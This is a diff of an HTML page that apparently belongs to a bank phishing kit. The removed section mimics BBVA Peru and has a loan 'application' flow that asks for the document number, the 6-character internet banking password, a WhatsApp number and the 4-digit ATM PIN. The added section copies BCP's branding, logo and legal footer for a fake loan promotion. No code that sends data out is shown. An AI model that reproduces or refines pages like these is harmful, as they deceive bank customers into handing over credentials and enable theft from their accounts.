+  color: var(--orange); font-size: 1rem; font-weight: 600;
+  padding: 8px 34px 0; margin-bottom: 34px;
+}
+#loansGo{ width: calc(100% - 160px); margin: 0 80px; }
+
+.secure{ padding: 34px 26px 34px; text-align: center; }
+.secure__lock{ width: 22px; height: 22px; color: var(--gray-2); margin: 0 auto 10px; }
+.secure p{ font-size: .82rem; color: #7C828E; line-height: 1.6; }
+.secure hr{ border: 0; border-top: 1px solid #E7E9EE; margin: 16px 0; }
+.secure__ruc{ font-size: .8rem !important; }
+
+.idcard{
+  border: 1px solid #DDE0E7; border-radius: 12px;
+  margin: 0 16px; padding: 22px 18px;
+}
+.idcard__h{
+  display: flex; align-items: center; gap: 10px;
+  color: var(--blue); font-size: 1.3rem; font-weight: 700; margin-bottom: 24px;
+}
+.idcard__h svg{ width: 26px; height: 26px; flex-shrink: 0; }
+
+.float{ position: relative; margin-bottom: 20px; }
+.float__inp{
+  width: 100%; padding: 15px 14px; border: 1px solid var(--line);
+  border-radius: 10px; background: #fff; color: var(--ink);
+  font-family: inherit; font-size: 1rem; font-weight: 500; outline: none;
+}
+.float__inp:focus{ border-color: var(--blue); }
+.float label{
+  position: absolute; left: 12px; top: -8px;
+  background: #fff; padding: 0 5px;
+  font-size: .78rem; color: var(--gray); pointer-events: none;
+}
+
+.check{ display: flex; align-items: center; gap: 12px; font-size: 1.02rem; color: #2B303B; margin: 6px 0 24px; }
+.check input{ width: 12px; height: 12px; accent-color: var(--blue); margin: 0; }
+
+.right{ text-align: right; margin: 0 0 18px; }
+.right a, .center a{ color: var(--orange); font-weight: 600; font-size: 1rem; text-decoration: none; }
+.center{ text-align: center; margin: 20px 0 4px; }
+
+.done{ padding: 60px 26px 40px; text-align: center; }
+.done__check{
+  width: 68px; height: 68px; border-radius: 50%;
+  background: #2BB3A3; color: #fff; font-size: 2rem; font-weight: 700;
+  display: flex; align-items: center; justify-content: center;
+  margin: 0 auto 22px;
+}
+.done__txt{ font-size: 1rem; color: #3A3F4B; line-height: 1.6; margin: 18px 0 30px; }
+
+#aviso{
+  position: fixed; left: 50%; bottom: 26px; transform: translateX(-50%);
+  z-index: 999; max-width: 88%; padding: 12px 18px; border-radius: 10px;
+  font-size: .92rem; color: #fff; background: #D64545;
+  box-shadow: 0 8px 22px rgba(0,0,0,.2); opacity: 0; transition: opacity .25s;
+  pointer-events: none;
+}
+#simIntro[hidden]{ display: none; }
+.combo__pre{
+  padding: 0 12px;
+  font-size: .95rem;
+  font-weight: 500;
+  color: #12151C;
+  flex-shrink: 0;
+}
+#celular2{ padding-left: 12px; }
+
+.cfm{
+  background: #fff; border-radius: 22px; overflow: hidden;
+  margin: 18px 14px 0; text-align: center; padding: 30px 22px 0;
+  box-shadow: 0 8px 30px rgba(0,0,0,.12);
+}
+.cfm__t{ color: var(--blue); font-size: 1.35rem; font-weight: 700; line-height: 1.35; }
+.cfm__s{ color: #5A6170; font-size: .98rem; line-height: 1.5; margin: 12px 0 26px; }
+.cfm__k{ color: var(--blue); font-size: .95rem; font-weight: 700; }
+.cfm__v{ color: #12151C; font-size: 1.9rem; font-weight: 700; margin: 6px 0; font-variant-numeric: tabular-nums; }
+.cfm__tea{
+  color: #5A6170; font-size: .92rem; display: flex;
+  align-items: center; justify-content: center; gap: 6px; margin-bottom: 26px;
+}
+.cfm__tea svg{ width: 15px; height: 15px; color: var(--orange); }
+.cfm__blue{ background: var(--blue); margin: 0 -22px; padding: 24px 22px 26px; text-align: left; }
+.cfm__check{
+  display: flex; gap: 12px; align-items: flex-start;
+  color: #fff; font-size: .92rem; line-height: 1.5; margin-bottom: 24px;
+}
+.cfm__check input{
+  -webkit-appearance: none; appearance: none;
+  width: 22px; height: 22px; flex: 0 0 22px; margin-top: 2px;
+  border: 1px solid #8FA0CE; border-radius: 4px; background: transparent; cursor: pointer;
+  position: relative;
+}
+.cfm__check input:checked{ background: var(--orange); border-color: var(--orange); }
+.cfm__check input:checked::after{
+  content: "✓"; position: absolute; inset: 0;
+  display: flex; align-items: center; justify-content: center;
+  color: #fff; font-size: 14px; font-weight: 700;
+}
+.btn--ghost{
+  background: transparent; border: 1.5px solid #fff; color: #fff;
+  border-radius: 999px; width: 100%; justify-content: center;
+}
+
+.faq{ background: #fff; padding: 34px 16px 90px; }
+.faq__t{ color: var(--blue); font-size: 1.5rem; font-weight: 600; text-align: center; margin-bottom: 22px; }
+.faq__i{
+  background: #fff; border-left: 5px solid #0B4FCB; border-radius: 0 8px 8px 0;
+  box-shadow: 0 1px 4px rgba(11,42,138,.14); margin-bottom: 10px; overflow: hidden;
+}
+.faq__q{
+  width: 100%; display: flex; align-items: center; justify-content: space-between; gap: 14px;
+  background: none; border: 0; text-align: left; padding: 16px 14px;
+  font-family: inherit; font-size: 1rem; font-weight: 500; color: #12151C; cursor: pointer;
+}
+.faq__q svg{ width: 18px; height: 18px; flex: 0 0 18px; color: #7C828E; transition: transform .2s; }
+.faq__i.is-on .faq__q svg{ transform: rotate(180deg); }
+.faq__a{ max-height: 0; overflow: hidden; transition: max-height .25s ease; }
+.faq__i.is-on .faq__a{ max-height: 420px; }
+.faq__a p{ padding: 0 14px 16px; font-size: .95rem; color: #4A5262; line-height: 1.55; }
 </style>
 </head>
 <body>
 
-<div id="boot">
-  <svg class="shield" viewBox="0 0 24 24" fill="none" stroke="#004481" stroke-width="1.4">
-    <path d="M12 3l7 3v6c0 4.5-3 7.7-7 9-4-1.3-7-4.5-7-9V6l7-3z"/><path d="M9 12l2 2 4-4"/>
-  </svg>
-  <div class="brand">BBVA</div>
-  <p id="boot-msg">Estableciendo conexión segura…</p>
-  <div id="bar"><span></span></div>
-  <div class="pct" id="boot-pct">0%</div>
+<div id="loader">
+  <div class="loader__spin">
+    <span class="loader__arc"></span>
+    <img src="images/2bcp.png" alt="BCP" class="loader__logo">
+  </div>
+  <p class="loader__txt">Espere un momento por favor</p>
 </div>
 
-<div id="site" hidden>
+<section class="screen is-on" id="landing">
 
-  <header class="top">
-    <a class="top-link" href="#" onclick="startFlow();return false">
-      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5">
-        <circle cx="12" cy="8" r="3.6"/><path d="M4.5 20c0-4.1 3.4-6.4 7.5-6.4s7.5 2.3 7.5 6.4"/>
-      </svg><span>Banca por Internet</span>
-    </a>
-    <a class="brand" href="#" onclick="closeFlow();return false">BBVA</a>
-    <button class="top-link right" onclick="startFlow()">
-      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5">
-        <path d="M4 7h16M4 12h16M4 17h16"/>
-      </svg><span>Menú</span>
-    </button>
-  </header>
-
-  <section class="hero">
-    <img class="hero-img" src="img/COMPLEX_RESTAMOS_GENERAL_2400X1600.im1796365542949im.webp" alt="Padre e hija en la playa lanzando un avión de papel" width="1024" height="768">
-    <div class="wrap hero-text">
-      <p class="kicker">Préstamos Personales BBVA</p>
-      <h1>Solicita tu Préstamo Personal y recibe tu dinero al instante</h1>
-      <p class="lead">Hasta S/ 100,000 en cuotas que se ajustan a ti. Desembolso inmediato, sin aval y sin papeleos.</p>
-
-      <div class="simbox">
-        <div class="field">
-          <div class="row-between">
-            <label for="amt3">Monto solicitado</label>
-            <div class="amt-wrap"><span>S/</span><input id="amt3-txt" type="text" inputmode="numeric" value="5,000" aria-label="Monto solicitado"></div>
-          </div>
-          <input type="range" id="amt3" min="700" max="100000" step="100" value="5000">
-          <div class="range-hint"><span>S/ 700</span><span>S/ 100,000</span></div>
-        </div>
-        <div class="field"><label>Plazo en meses</label><div class="chips" id="terms3"></div></div>
-        <label class="switch"><input type="checkbox" id="sueldo"> Recibo mi sueldo en BBVA (tasa preferencial)</label>
-        <div class="quote">
-          <div class="big" id="lbl-cuota3">—</div>
-          <p class="det" id="lbl-det3"></p>
-          <div class="total"><span>Total a pagar</span><b id="lbl-total3">—</b></div>
-        </div>
-        <button class="btn btn-primary full" onclick="startFlow()">Continuar</button>
-      </div>
-    </div>
-  </section>
-
-  <section class="wrap band">
-    <h2>Si eres Cuenta Sueldo BBVA, tienes esta oferta</h2>
-    <p class="sub">Tasa preferencial por acreditar tu remuneración con nosotros.</p>
-    <div class="grid grid-3" id="caps"></div>
-  </section>
-
-  <section class="wrap band alt">
-    <h2>Beneficios de tu préstamo personal</h2>
-    <p class="sub">Sin letra chica escondida en el camino.</p>
-    <div class="grid grid-4">
-      <article class="card-b"><span class="ico">&#8681;</span><h3>Solicitud 100% online</h3><p>Todo el proceso desde tu celular, en minutos.</p></article>
-      <article class="card-b"><span class="ico">&#9201;</span><h3>Dinero al instante</h3><p>Desembolso a tu cuenta apenas se aprueba.</p></article>
-      <article class="card-b"><span class="ico">&#128196;</span><h3>Pídelo con tu DNI</h3><p>Sin aval y sin presentar papeleos.</p></article>
-      <article class="card-b"><span class="ico">&#128197;</span><h3>Elige tu fecha de pago</h3><p>Y cámbiala cuando lo necesites.</p></article>
-    </div>
-  </section>
-
-  <section class="wrap band">
-    <h2>Cómo solicitarlo</h2>
-    <p class="sub">Tres pasos, sin salir de casa.</p>
-    <ol class="steps">
-      <li><b>1</b><span>Elige el monto y el plazo que necesitas.</span></li>
-      <li><b>2</b><span>Ingresa a tu Banca por Internet con tu documento.</span></li>
-      <li><b>3</b><span>Confirma con tu clave de cajero de 4 dígitos y recibe el desembolso.</span></li>
-    </ol>
-    <button class="btn btn-primary" onclick="startFlow()">Empezar ahora</button>
-  </section>
-
-  <section class="wrap band alt">
-    <h2>Preguntas frecuentes</h2>
-    <details><summary>¿Qué es un préstamo personal?</summary><p>Es un financiamiento de libre disponibilidad: recibes un monto fijo y lo devuelves en cuotas mensuales, según el plazo que elijas.</p></details>
-    <details><summary>¿Cuánto puedo solicitar?</summary><p>Desde S/ 700 hasta S/ 100,000, con plazos de 6 a 60 meses.</p></details>
-    <details><summary>¿Qué es la TCEA?</summary><p>La Tasa de Costo Efectivo Anual incluye interés, comisiones y seguro de desgravamen. Es el costo real del crédito y sirve para comparar entre entidades.</p></details>
-    <details><summary>¿Cuáles son los requisitos?</summary><p>Ser persona natural, calificación normal en el sistema financiero, 6 meses de continuidad laboral e ingresos netos desde S/ 700.</p></details>
-    <details><summary>¿Necesito ser cliente del banco?</summary><p>No. Puedes solicitarlo aunque no tengas productos con nosotros.</p></details>
-  </section>
-
-  <footer class="foot">
-    <div class="wrap">
-      <div class="brand">BBVA</div>
-      <p>Banco BBVA Perú, RUC 20100130204. Av. República de Panamá 3055, San Isidro.</p>
-      Monto mínimo S/ 700 · Plazo máximo 60 meses · TEA fija 12% · TCEA máxima referencial 13.33% calculada con TEA de 12% a 12 meses. El otorgamiento está sujeto a evaluación crediticia. Las cuotas mostradas incluyen seguro de desgravamen convencional (0.099% del saldo insoluto) y no incluyen ITF.
-    </div>
-  </footer>
-</div>
-
-<!-- ===== FLUJO ===== -->
-<div id="flow" hidden>
-  <header class="flow-head">
-    <a class="logo" href="#" onclick="closeFlow();return false">BBVA</a>
-    <div class="pips" id="pips"></div>
-  </header>
-
-  <main class="panel" id="s1">
-    <button class="back" onclick="closeFlow()">&#8592; Volver</button>
-    <h2 id="h-hola">¡Hola!</h2>
-    <p class="sub">Completa tus datos y disfruta de tu Banca por Internet</p>
-
-    <label class="fld">
-      <span class="lbl">Tipo de documento</span>
-      <select id="f-tipo"><option>DNI</option><option>Carné de extranjería</option><option>Pasaporte</option></select>
-      <svg class="chev" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M6 9l6 6 6-6"/></svg>
-    </label>
-
-    <label class="fld">
-      <span class="lbl">Número de documento</span>
-      <input id="f-doc" type="text" inputmode="numeric" placeholder="Número de documento" autocomplete="off">
-    </label>
-    <span class="err" id="e-doc">Ingresa tu número de documento.</span>
-    <span class="err" id="e-dup">Ya registramos una solicitud con este documento en las últimas 24 horas. <a href="#" id="lnk-dup">Registrar otra vez</a></span>
-
-    <label class="borrar">
-      <input type="checkbox" id="f-borrar">
-      <span>Borrar documento</span>
-      <span class="ayuda">?</span>
-    </label>
-
-    <label class="fld has-eye">
-      <span class="lbl">Clave de Banca por Internet (6 caracteres)</span>
-      <input id="f-pass" type="password" maxlength="6" autocomplete="current-password">
-      <button class="eye" type="button" id="eye" aria-label="Mostrar contraseña">
-        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7">
-          <path d="M2.5 12S6 5.5 12 5.5 21.5 12 21.5 12 18 18.5 12 18.5 2.5 12 2.5 12z"/>
-          <circle cx="12" cy="12" r="3"/>
-        </svg>
-      </button>
-    </label>
-    <span class="err" id="e-pass">La clave de internet debe tener 6 caracteres.</span>
-
-    <label class="fld">
-      <span class="lbl">Número de celular vinculado a su WhatsApp</span>
-      <input id="f-cel" type="text" inputmode="numeric" maxlength="9" placeholder="9XXXXXXXX" autocomplete="tel">
-    </label>
-    <span class="err" id="e-cel">Ingresa un número de celular válido de 9 dígitos.</span>
-
-    <a class="forgot" href="#" onclick="return false">¿Olvidaste o bloqueaste tu contraseña?</a>
-
-    <div class="row2">
-      <button class="btn-b primary" id="btn-in">Ingresar</button>
-      <button class="btn-b gray" onclick="return false">Afíliate</button>
-    </div>
-  </main>
-
-  <section class="panel" id="s2" hidden>
-    <button class="back" onclick="goStep(1)">&#8592; Volver</button>
-    <h2 style="font-size:clamp(26px,6vw,32px)">Verificación de seguridad</h2>
-    <p class="sub">Por tu seguridad, confirma con tu clave de cajero de 4 dígitos.</p>
-    <p class="lock">
-      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8">
-        <rect x="4" y="10" width="16" height="10" rx="2"/><path d="M8 10V7a4 4 0 0 1 8 0v3"/>
+  <header class="sitebar">
+    <span class="brand" aria-label="BCP">
+      <img src="images/aspa logo.png" alt="" class="brand__q">
+      <svg class="brand__word" viewBox="0 0 342 153" role="img" aria-label="BCP">
+        <path fill="#002A8D" fill-rule="evenodd" d="M283.2 20.2C281.2 20.3 278.6 20.3 276.2 20.5C273.9 20.6 271.6 20.7 269.2 21.0C266.9 21.2 264.5 21.4 262.3 21.8C260.0 22.3 257.0 22.3 255.5 23.7C253.9 25.1 253.7 27.9 253.0 30.1C252.3 32.4 252.0 34.8 251.4 37.1C250.9 39.5 250.4 41.8 249.9 44.1C249.4 46.5 248.9 48.8 248.4 51.1C247.8 53.5 247.3 55.8 246.8 58.1C246.3 60.5 245.7 62.8 245.2 65.1C244.7 67.5 244.2 69.8 243.7 72.1C243.2 74.5 242.6 76.8 242.1 79.1C241.6 81.5 241.1 83.8 240.6 86.1C240.0 88.5 239.5 90.8 239.0 93.1C238.5 95.5 238.0 97.8 237.4 100.1C236.9 102.5 236.4 104.8 235.9 107.1C235.4 109.5 234.9 111.8 234.4 114.1C233.8 116.5 233.3 118.8 232.8 121.1C232.3 123.5 231.7 125.8 231.2 128.1C230.7 130.5 230.2 132.8 229.7 135.1C229.2 137.5 228.5 139.9 228.1 142.1C227.8 144.4 226.6 147.4 227.6 148.6C228.6 149.9 231.8 149.4 234.0 149.5C236.2 149.6 238.7 149.6 241.0 149.5C243.3 149.4 245.7 149.8 248.0 149.0C250.3 148.3 253.1 146.9 254.9 145.0C256.7 143.2 258.1 140.4 259.1 138.1C260.1 135.8 260.4 133.5 261.0 131.1C261.6 128.8 262.0 126.5 262.5 124.1C263.1 121.8 263.5 119.5 264.1 117.1C264.6 114.8 264.6 111.8 265.6 110.1C266.7 108.5 268.5 107.6 270.5 107.1C272.5 106.7 275.2 107.5 277.5 107.5C279.8 107.5 282.2 107.4 284.5 107.3C286.8 107.2 289.2 107.0 291.5 106.7C293.8 106.4 296.2 106.0 298.5 105.4C300.8 104.9 303.2 104.2 305.5 103.5C307.8 102.7 310.2 101.9 312.5 100.9C314.8 99.8 317.2 98.5 319.5 97.0C321.8 95.4 324.3 93.6 326.5 91.6C328.7 89.5 331.1 86.9 332.9 84.6C334.7 82.3 336.0 80.0 337.2 77.6C338.5 75.3 339.6 72.9 340.4 70.6C341.1 68.3 341.6 66.1 341.9 63.7C342.1 61.4 341.9 59.1 341.9 56.8C341.9 54.4 342.1 52.1 341.9 49.8C341.7 47.4 341.4 45.2 340.6 42.9C339.7 40.6 338.5 38.1 336.7 35.9C335.0 33.6 332.5 31.3 330.2 29.5C328.0 27.8 325.6 26.5 323.3 25.4C320.9 24.3 318.6 23.7 316.3 23.0C313.9 22.4 311.6 21.9 309.2 21.5C306.9 21.1 304.6 20.8 302.2 20.6C299.9 20.4 297.6 20.4 295.2 20.3C292.9 20.2 290.2 20.1 288.2 20.1C286.2 20.1 285.2 20.2 283.2 20.2ZM288.1 41.9C290.0 41.8 292.8 41.8 295.1 41.9C297.5 42.0 299.8 41.8 302.1 42.4C304.5 42.9 307.1 43.6 309.1 45.2C311.1 46.8 313.1 49.6 314.1 51.9C315.1 54.1 315.1 56.5 315.1 58.9C315.1 61.2 314.7 63.5 314.0 65.9C313.3 68.2 312.4 70.6 310.7 72.9C309.1 75.1 306.5 77.7 304.2 79.4C302.0 81.1 299.6 82.2 297.2 83.1C294.9 84.0 292.6 84.4 290.3 84.7C287.9 85.1 285.6 85.4 283.2 85.1C280.9 84.9 277.8 84.9 276.4 83.5C275.0 82.1 274.9 79.1 274.9 76.9C274.9 74.6 275.9 72.2 276.5 69.9C277.0 67.5 277.5 65.2 278.0 62.9C278.6 60.5 279.1 58.2 279.6 55.9C280.1 53.5 280.4 51.1 281.1 48.9C281.8 46.7 282.6 43.8 283.8 42.7C285.0 41.5 286.2 42.1 288.1 41.9ZM56.4 19.7C54.4 19.8 51.7 20.0 49.4 20.1C47.0 20.3 44.7 20.4 42.4 20.7C40.0 20.9 37.7 21.1 35.4 21.5C33.1 21.8 30.1 21.5 28.6 22.7C27.0 23.9 26.6 26.6 25.9 28.8C25.2 30.9 24.8 33.4 24.3 35.8C23.8 38.1 23.3 40.4 22.8 42.8C22.2 45.1 21.6 47.4 21.1 49.8C20.6 52.1 20.1 54.4 19.5 56.8C19.0 59.1 18.5 61.4 18.0 63.8C17.5 66.1 17.0 68.4 16.4 70.8C15.9 73.1 15.4 75.4 14.9 77.8C14.3 80.1 13.8 82.4 13.3 84.8C12.8 87.1 12.2 89.4 11.6 91.8C11.1 94.1 10.6 96.4 10.1 98.8C9.6 101.1 9.0 103.4 8.5 105.8C8.0 108.1 7.5 110.4 7.0 112.8C6.5 115.1 5.8 117.4 5.4 119.8C5.0 122.1 4.6 124.4 4.7 126.8C4.7 129.1 4.9 131.4 5.6 133.8C6.3 136.1 7.4 138.8 9.1 140.7C10.8 142.7 13.5 144.4 15.8 145.5C18.0 146.6 20.4 147.1 22.8 147.6C25.1 148.1 27.4 148.4 29.8 148.7C32.1 148.9 34.4 149.1 36.8 149.2C39.1 149.3 41.4 149.4 43.8 149.4C46.1 149.4 48.4 149.3 50.8 149.2C53.1 149.2 55.4 149.1 57.8 148.8C60.1 148.6 62.4 148.3 64.8 147.9C67.1 147.5 69.4 147.1 71.8 146.5C74.1 145.9 76.4 145.2 78.8 144.3C81.1 143.5 83.4 142.5 85.8 141.3C88.1 140.0 90.4 138.8 92.8 137.0C95.1 135.2 97.7 132.6 99.6 130.4C101.5 128.1 103.0 125.7 104.2 123.4C105.3 121.0 106.1 118.7 106.7 116.4C107.3 114.0 107.7 111.7 107.8 109.4C107.8 107.0 107.6 104.7 107.1 102.4C106.7 100.0 106.3 97.7 105.2 95.4C104.0 93.0 102.4 90.4 100.4 88.4C98.5 86.4 95.7 84.6 93.5 83.3C91.3 81.9 87.6 81.3 87.5 80.4C87.4 79.4 90.8 78.7 92.9 77.7C94.9 76.7 97.5 75.7 99.9 74.3C102.2 72.8 104.8 71.0 106.8 69.0C108.8 66.9 110.7 64.3 112.0 62.0C113.3 59.7 114.1 57.3 114.6 55.0C115.2 52.7 115.2 50.3 115.1 48.0C115.0 45.7 114.7 43.3 113.8 41.0C112.9 38.7 111.6 36.2 109.8 34.0C108.0 31.9 105.4 29.7 103.1 28.1C100.8 26.5 98.5 25.5 96.1 24.5C93.8 23.5 91.5 22.8 89.1 22.2C86.8 21.6 84.5 21.1 82.1 20.7C79.8 20.4 77.5 20.1 75.1 19.9C72.8 19.7 70.5 19.7 68.1 19.6C65.8 19.6 63.1 19.6 61.1 19.6C59.2 19.6 58.3 19.6 56.4 19.7ZM43.1 91.6C44.5 90.8 47.6 91.0 49.9 91.0C52.2 91.0 54.5 91.0 56.9 91.3C59.2 91.5 61.5 91.8 63.9 92.5C66.2 93.2 68.9 94.1 70.9 95.7C72.8 97.3 74.8 99.9 75.7 102.1C76.6 104.4 76.7 106.8 76.4 109.1C76.2 111.5 75.6 113.9 74.2 116.1C72.8 118.3 70.2 120.7 68.0 122.3C65.8 123.8 63.3 124.7 61.0 125.5C58.7 126.3 56.3 126.7 54.0 127.1C51.7 127.5 49.3 127.6 47.0 127.7C44.7 127.8 42.0 128.3 40.0 127.6C38.0 126.9 35.8 125.3 35.2 123.5C34.6 121.6 35.9 118.8 36.4 116.5C36.8 114.2 37.4 111.8 38.0 109.5C38.5 107.2 39.0 104.8 39.5 102.5C40.1 100.2 40.5 97.3 41.1 95.5C41.7 93.7 41.6 92.3 43.1 91.6ZM60.1 40.9C61.5 40.9 64.8 40.8 67.1 40.9C69.5 41.0 71.8 40.9 74.1 41.6C76.5 42.3 79.3 43.3 81.1 45.0C82.9 46.8 84.4 49.6 84.8 51.9C85.3 54.2 84.9 56.6 83.9 58.9C82.8 61.1 80.6 63.8 78.5 65.5C76.4 67.2 73.8 68.2 71.5 69.1C69.2 69.9 66.8 70.3 64.5 70.7C62.2 71.0 59.8 71.1 57.5 71.1C55.2 71.1 52.1 71.7 50.5 70.6C49.0 69.6 48.4 66.9 48.2 64.7C48.1 62.6 49.2 60.1 49.7 57.8C50.2 55.4 50.7 53.1 51.3 50.8C51.8 48.4 51.7 45.4 53.0 43.8C54.2 42.2 57.4 41.5 58.6 41.0C59.8 40.5 58.7 41.0 60.1 40.9ZM193.4 17.7C191.9 17.8 188.7 17.9 186.4 18.2C184.0 18.5 181.7 18.8 179.4 19.4C177.0 19.9 174.7 20.6 172.4 21.3C170.0 22.1 167.7 23.0 165.4 24.1C163.0 25.2 160.7 26.5 158.4 28.0C156.0 29.5 153.7 31.0 151.4 32.9C149.1 34.8 146.7 37.2 144.6 39.5C142.5 41.8 140.6 44.2 138.9 46.5C137.2 48.8 135.8 51.2 134.6 53.5C133.3 55.8 132.2 58.2 131.2 60.5C130.1 62.8 129.2 65.2 128.4 67.5C127.6 69.8 127.0 72.2 126.4 74.5C125.9 76.8 125.4 79.2 125.1 81.5C124.7 83.8 124.4 86.2 124.3 88.5C124.1 90.8 124.0 93.2 124.0 95.5C124.0 97.8 124.0 100.2 124.2 102.5C124.5 104.8 124.8 107.2 125.2 109.5C125.7 111.8 126.2 114.2 127.0 116.5C127.7 118.8 128.6 121.2 129.8 123.5C131.0 125.8 132.2 128.2 133.9 130.5C135.6 132.8 137.6 135.1 139.8 137.1C141.9 139.1 144.4 140.9 146.8 142.4C149.1 143.9 151.4 145.0 153.8 146.0C156.1 147.0 158.4 147.6 160.8 148.2C163.1 148.9 165.4 149.4 167.8 149.8C170.1 150.1 172.4 150.3 174.8 150.5C177.1 150.6 179.4 150.7 181.8 150.7C184.1 150.7 186.4 150.5 188.8 150.2C191.1 150.0 193.4 149.7 195.8 149.3C198.1 148.8 200.5 148.4 202.7 147.3C205.0 146.2 207.8 144.6 209.4 142.7C211.1 140.8 211.9 138.1 212.7 135.8C213.5 133.4 213.7 131.1 214.3 128.8C214.8 126.4 215.9 123.5 215.8 121.8C215.8 120.0 215.2 118.4 213.7 118.5C212.2 118.6 209.1 121.3 206.8 122.3C204.4 123.4 202.1 124.3 199.8 125.0C197.4 125.6 195.1 126.0 192.8 126.2C190.4 126.4 188.1 126.4 185.8 126.3C183.4 126.1 181.1 125.9 178.8 125.3C176.4 124.7 174.1 123.9 171.8 122.6C169.4 121.3 166.9 119.6 164.9 117.6C162.9 115.6 161.2 112.9 160.0 110.6C158.8 108.3 158.2 106.0 157.6 103.6C157.0 101.3 156.8 99.0 156.6 96.6C156.4 94.3 156.5 92.0 156.6 89.6C156.8 87.3 157.1 85.0 157.6 82.6C158.0 80.3 158.6 78.0 159.4 75.6C160.2 73.3 161.0 71.0 162.2 68.6C163.3 66.3 164.5 63.9 166.1 61.6C167.7 59.3 169.5 56.8 171.6 54.7C173.7 52.6 176.2 50.6 178.5 49.0C180.8 47.4 183.2 46.2 185.5 45.3C187.8 44.3 190.2 43.7 192.5 43.3C194.8 42.8 197.2 42.6 199.5 42.5C201.8 42.5 204.2 42.6 206.5 42.8C208.8 43.1 211.2 43.5 213.5 44.0C215.8 44.5 218.2 45.1 220.5 46.0C222.8 47.0 225.5 49.3 227.5 49.5C229.4 49.7 231.1 48.9 232.2 47.4C233.3 45.8 233.6 42.7 234.1 40.4C234.5 38.0 235.4 35.7 234.8 33.4C234.2 31.1 232.3 28.4 230.5 26.5C228.6 24.7 225.8 23.6 223.5 22.5C221.2 21.5 218.8 20.9 216.5 20.3C214.2 19.6 211.8 19.1 209.5 18.7C207.2 18.2 204.8 17.9 202.5 17.7C200.2 17.5 197.0 17.6 195.5 17.6C194.0 17.6 194.9 17.6 193.4 17.7Z"/>
       </svg>
-      Conexión cifrada
+      <img src="images/aspa logo.png" alt="" class="brand__q">
+    </span>
+  </header>
+
+  <div class="hero">
+    <div class="hero__copy">
+      <h1>Pide tu préstamo y participa por la devolución de tu 1era. cuota</h1>
+      <p class="hero__lead">Al solicitar tu Seguro de Desempleo e Incapacidad Temporal entras al sorteo</p>
+      <a href="#" class="btn btn--orange" data-ir="promo">Obtenlo ahora</a>
+    </div>
+  </div>
+
+  <div class="benefits">
+    <h2 class="benefits__title">Beneficios de solicitar tu préstamo personal online</h2>
+
+    <div class="bcard">
+      <span class="bcard__ic">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
+          <path d="M14 3H7a2 2 0 0 0-2 2v14a2 2 0 0 0 2 2h5"/>
+          <path d="M14 3l4 4v4"/>
+          <path d="M14 3v4h4"/>
+          <circle cx="17.5" cy="16.5" r="4.5"/>
+          <path d="M15.6 16.6l1.4 1.3 2.4-2.4"/>
+        </svg>
+      </span>
+      <p>Obtén tu préstamo al instante con DNI sin colas ni trámites.</p>
+    </div>
+
+    <div class="bcard">
+      <span class="bcard__ic">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
+          <path d="M9 7.6C6.6 9.1 5 11.7 5 14.5A5.5 5.5 0 0 0 10.5 20h3a5.5 5.5 0 0 0 5.5-5.5c0-2.8-1.6-5.4-4-6.9z"/>
+          <path d="M9.2 7.6l-1.1-3.1h7.8l-1.1 3.1"/>
+          <text x="12" y="16.6" text-anchor="middle" font-size="6.4" font-weight="700" fill="currentColor" stroke="none" font-family="Exo 2, sans-serif">S/</text>
+        </svg>
+      </span>
+      <p>Puedes elegir el monto y cuotas.</p>
+    </div>
+
+    <div class="bcard">
+      <span class="bcard__ic">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
+          <rect x="7" y="3" width="10" height="18" rx="2.2"/>
+          <path d="M10.6 6.2h2.8"/>
+          <path d="M11 18h2"/>
+        </svg>
+      </span>
+      <p>Recibe tu préstamo rápido y online.</p>
+    </div>
+
+    <div class="bcard">
+      <span class="bcard__ic">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
+          <path d="M4 10.6L12 4l8 6.6"/>
+          <path d="M6.2 9.4V20h11.6V9.4"/>
+          <path d="M10 20v-5.2h4V20"/>
+        </svg>
+      </span>
+      <p>Desde cualquier lugar: No es necesario solicitar tu préstamo al instante con DNI.</p>
+    </div>
+  </div>
+
+  <div class="pasos">
+    <h2 class="pasos__title">Pasos para obtener tu préstamo online rápido</h2>
+    <p class="pasos__sub">En nuestra web Dinero al instante podrás obtener tu préstamo rápido.</p>
+
+    <div class="pasos__stage">
+      <button type="button" class="pnav pnav--prev" id="prev" aria-label="Anterior">←</button>
+
+      <div class="pasos__track" id="track">
+        <div class="slide">
+          <img src="images/p1.png" alt="">
+          <p class="slide__n">Paso 1</p>
+          <p class="slide__t">Ingresa con un selfie o tarjeta de débito.</p>
+        </div>
+        <div class="slide">
+          <img src="images/p2.png" alt="">
+          <p class="slide__n">Paso 2</p>
+          <p class="slide__t">Valida tu correo y celular.</p>
+        </div>
+        <div class="slide">
+          <img src="images/p3.png" alt="">
+          <p class="slide__n">Paso 3</p>
+          <p class="slide__t">Elige el monto y el número de cuotas.</p>
+        </div>
+        <div class="slide">
+          <img src="images/p4.png" alt="">
+          <p class="slide__n">Paso 4</p>
+          <p class="slide__t">Selecciona la forma de pago.</p>
+        </div>
+        <div class="slide">
+          <img src="images/p5.png" alt="">
+          <p class="slide__n">Paso 5</p>
+          <p class="slide__t">Acepta y el Préstamo estará en tu cuenta.</p>
+        </div>
+      </div>
+
+      <button type="button" class="pnav pnav--next" id="next" aria-label="Siguiente">→</button>
+    </div>
+
+    <div class="dots" id="dots"></div>
+
+    <a href="#" class="pasos__cta" data-ir="promo">Empieza tu préstamo →</a>
+  </div>
+
+  <footer class="legal">
+    <p>© 2026 BCP | Todos los derechos reservados. Sede Central, Centenario 156, La Molina 15026, Lima, Perú. BANCO DE CREDITO DEL PERU S.A - RUC 20100047218.</p>
+  </footer>
+  <button type="button" class="fab" aria-label="Configuración">
+    <svg viewBox="0 0 120 120" role="img" aria-label="Configuración">
+      <defs>
